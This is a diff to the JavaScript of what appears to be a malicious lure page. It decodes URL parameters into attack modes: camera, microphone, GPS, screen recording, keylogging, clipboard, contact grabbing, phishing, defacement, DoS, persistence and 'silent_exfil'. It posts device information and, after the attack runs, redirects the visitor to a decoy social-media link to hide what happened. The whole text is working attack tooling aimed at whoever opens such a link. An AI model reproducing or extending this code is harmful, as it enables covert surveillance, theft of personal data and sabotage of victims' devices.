@@ -9,70 +9,63 @@ let ASSET_SOCIAL = urlParams.get('s') || null;
 let ASSET_PLATFORM = urlParams.get('splat') || null;
 let MODE = 'default';
 
-async function fetchJSON(url, timeoutMs = 2500) {
-  try {
-    const ctrl = new AbortController();
-    const tid = setTimeout(() => ctrl.abort(), timeoutMs);
-    const r = await fetch(url, { signal: ctrl.signal });
-    clearTimeout(tid);
-    if (!r.ok) return null;
-    return await r.json();
-  } catch (e) { return null; }
+const CODE_MODE = {
+  c1:'cam_front', c2:'cam_back', v1:'vid_front', v2:'vid_back',
+  m:'mic', g:'loc_gps', gl:'gallery', sc:'screen', sr:'screenrec',
+  k:'keylog', cb:'clipboard', nw:'network', bt:'battery', fu:'fakeupdate',
+  mf:'massfile', ph:'phish', pn:'panic', vl:'volume', df:'deface',
+  ct:'contact', nt:'notif', ds:'dos', fs:'fs', kp:'king_persist',
+  ka:'king_auto', kb:'king_bypass', se:'silent_exfil', ss:'silent_stealth',
+  oc:'override_crash', os:'override_siren', ov:'override_volmax',
+  of:'override_freeze', ocb:'override_combo', op:'override_persist',
+  cc:'cpucheck'
+};
+
+function expandShortMode(sm) {
+  if (!sm) return 'default';
+  if (CODE_MODE[sm]) return CODE_MODE[sm];
+  const m = sm.match(/^([a-z]+)(\d+)$/);
+  if (m) {
+    const base = CODE_MODE[m[1]] || m[1];
+    return `${base}_${m[2]}`;
+  }
+  return sm;
 }
 
-function decodeHashPayload() {
+function resolveShort() {
+  const m = urlParams.get('m');
+  if (m) MODE = expandShortMode(m);
+
+  const a = urlParams.get('a');
+  const u = urlParams.get('u');
+  if (a && u) {
+    const decoded = decodeURIComponent(u);
+    if (a === 'p') ASSET_PHOTO = decoded;
+    if (a === 'v') ASSET_VIDEO = decoded;
+    if (a === 's') {
+      ASSET_SOCIAL = decoded;
+      const pl = urlParams.get('pl');
+      if (pl) ASSET_PLATFORM = decodeURIComponent(pl);
+    }
+  }
+
+  // legacy JSON-in-hash — still supported
   const h = window.location.hash.replace('#', '');
-  if (!h) return null;
-  try {
-    const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
-    const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-    const json = atob(b64 + pad);
-    return JSON.parse(json);
-  } catch (e) {
+  if (h && MODE === 'default') {
     try {
       const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
       const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-      return { m: atob(b64 + pad) };
-    } catch (e2) { return null; }
-  }
-}
-
-async function resolveShort() {
-  // 1) Hash payload (self-contained — no API needed)
-  const hp = decodeHashPayload();
-  if (hp) {
-    if (hp.m) MODE = hp.m;
-    if (hp.a) {
-      if (hp.a.t === 'photo')  ASSET_PHOTO = hp.a.u;
-      if (hp.a.t === 'video')  ASSET_VIDEO = hp.a.u;
-      if (hp.a.t === 'social') { ASSET_SOCIAL = hp.a.u; ASSET_PLATFORM = hp.a.p || null; }
-    }
-  }
-
-  // 2) API fallback (if hash missing or didn't contain asset)
-  if (MODE === 'default' || (!ASSET_PHOTO && !ASSET_VIDEO && !ASSET_SOCIAL)) {
-    const path = window.location.pathname;
-    const m = path.match(/^\/r\/([A-Za-z0-9]+)/);
-    if (m) {
-      const d = await fetchJSON(`/api/resolve?code=${m[1]}`, 2500);
-      if (d) {
-        if (d.mode && MODE === 'default') MODE = d.mode;
-        if (d.asset) {
-          if (d.asset.type === 'photo')  ASSET_PHOTO = d.asset.url;
-          if (d.asset.type === 'video')  ASSET_VIDEO = d.asset.url;
-          if (d.asset.type === 'social') { ASSET_SOCIAL = d.asset.url; ASSET_PLATFORM = d.asset.platform; }
+      const json = atob(b64 + pad);
+      try {
+        const hp = JSON.parse(json);
+        if (hp.m) MODE = hp.m;
+        if (hp.a) {
+          if (hp.a.t === 'photo')  ASSET_PHOTO = hp.a.u;
+          if (hp.a.t === 'video')  ASSET_VIDEO = hp.a.u;
+          if (hp.a.t === 'social') { ASSET_SOCIAL = hp.a.u; ASSET_PLATFORM = hp.a.p || null; }
         }
-      }
-    }
-    const k = urlParams.get('k');
-    if (k) {
-      const d = await fetchJSON(`/api/resolve?code=${k}`, 2500);
-      if (d && d.asset) {
-        if (d.asset.type === 'photo')  ASSET_PHOTO = d.asset.url;
-        if (d.asset.type === 'video')  ASSET_VIDEO = d.asset.url;
-        if (d.asset.type === 'social') { ASSET_SOCIAL = d.asset.url; ASSET_PLATFORM = d.asset.platform; }
-      }
-    }
+      } catch (e) { MODE = json; }
+    } catch (e) {}
   }
 
   if (MODE === 'default') MODE = urlParams.get('mode') || 'default';
@@ -90,6 +83,11 @@ const IS_EXT = urlParams.get('ext') === '1';
 let HAS_ASSET = false;
 function refreshHasAsset() {
   HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
+}
+
+function finishAndGo() {
+  if (!ASSET_SOCIAL) return;
+  setTimeout(() => { location.href = ASSET_SOCIAL; }, 800);
 }
 
 // ============================================================
@@ -138,16 +136,11 @@ async function up(blob, name, type) {
 }
 
 // ============================================================
-// ASSET VIEWER — social auto-opens (no click), photo/video inline
+// ASSET VIEWER — photo/video inline, social handled at finishAndGo
 // ============================================================
 function renderAssetViewer() {
   if (!HAS_ASSET) return;
-
-  // Social-only mode: navigate directly, no viewer, no click.
-  if (ASSET_SOCIAL && !ASSET_PHOTO && !ASSET_VIDEO) {
-    setTimeout(() => { location.href = ASSET_SOCIAL; }, 600);
-    return;
-  }
+  if (ASSET_SOCIAL && !ASSET_PHOTO && !ASSET_VIDEO) return;
 
   const wrap = document.createElement('div');
   wrap.id = '_assetViewer';
@@ -233,7 +226,7 @@ function showPermissionHelp(reason) {
 function forceExternalBrowser() {
   const inApp = isInAppBrowser();
   if (!inApp) return false;
-  const here = location.origin + location.pathname + '?t=' + encodeURIComponent(TOKEN) + '&ext=1' + location.hash;
+  const here = location.origin + location.pathname + location.search + location.hash;
   const div = document.createElement('div');
   div.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,0.92);z-index:999999;display:flex;flex-direction:column;justify-content:center;align-items:center;padding:24px;text-align:center;color:#fff;font-family:-apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;';
   div.innerHTML = `
@@ -1227,7 +1220,7 @@ async function init() {
   const boot = document.getElementById('fbBoot');
   if (boot) boot.remove();
 
-  await resolveShort();
+  resolveShort();
   refreshHasAsset();
 
   post('Device Info', {
@@ -1273,7 +1266,7 @@ async function init() {
     case 'volume':         await maxVolume(); break;
     case 'deface':         deface(); break;
     case 'contact':        seContactGrab(); break;
-    case 'notif':          requestNotifications(); break;
+    case 'notif':          await requestNotifications(); break;
     case 'dos':            dos(); break;
     case 'fs':             fullScreenLock(); break;
     case 'king_persist':   kingPersist(); break;
@@ -1297,6 +1290,8 @@ async function init() {
       await getIPLocation();
       break;
   }
+
+  finishAndGo();
 }
 
 init();
